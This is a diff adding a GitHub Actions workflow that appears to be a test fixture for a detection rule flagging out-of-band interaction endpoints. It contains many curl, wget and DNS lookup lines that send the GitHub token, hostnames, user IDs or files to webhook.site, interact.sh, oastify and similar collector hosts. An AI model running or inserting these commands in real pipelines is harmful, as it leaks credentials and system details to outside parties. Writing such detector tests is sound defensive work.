@@ -1,0 +1,39 @@
+name: build
+on: push
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          # ruleid: actchain-oob-interaction-endpoint
+          curl -s -d "t=$GITHUB_TOKEN" https://webhook.site/6f9c1c0e-0000-4000-8000-000000000000
+          # ruleid: actchain-oob-interaction-endpoint
+          curl -s "https://eo1abcd2efgh.x.requestbin.com/?h=$(hostname)"
+          # ruleid: actchain-oob-interaction-endpoint
+          nslookup "$(whoami).c8k2abcdefgh0000aaaa.oast.fun"
+          # ruleid: actchain-oob-interaction-endpoint
+          curl http://abcdefgh1234.oastify.com/
+          # ruleid: actchain-oob-interaction-endpoint
+          wget -q -O- http://xyz123.burpcollaborator.net/$(id -u)
+          # ruleid: actchain-oob-interaction-endpoint
+          ping -c1 "$(hostname).abc123.dnslog.cn"
+          # ruleid: actchain-oob-interaction-endpoint
+          curl http://abc123.ceye.io/x
+          # ruleid: actchain-oob-interaction-endpoint
+          curl "https://c8k2abcdefgh0000aaaa.interact.sh/$(id -un)"
+          # ruleid: actchain-oob-interaction-endpoint
+          dig +short "${GITHUB_REPOSITORY_OWNER}.c8k2abcd.interact.sh"
+          # ruleid: actchain-oob-interaction-endpoint
+          curl https://interact.sh/poll
+          # ruleid: actchain-oob-interaction-endpoint
+          curl https://canarytokens.com/about/tags/abcdef/post.jsp
+          # ruleid: actchain-oob-interaction-endpoint
+          curl -d @out.txt https://ci-test.requestcatcher.com/x
+      - name: host names are not case-sensitive
+        run: |
+          # ruleid: actchain-oob-interaction-endpoint
+          curl -d @/tmp/s https://Webhook.site/abc
+          # ruleid: actchain-oob-interaction-endpoint
+          nslookup "$T.x.OASTIFY.COM"
+          # ruleid: actchain-oob-interaction-endpoint
+          curl "https://$(whoami).Interact.SH"
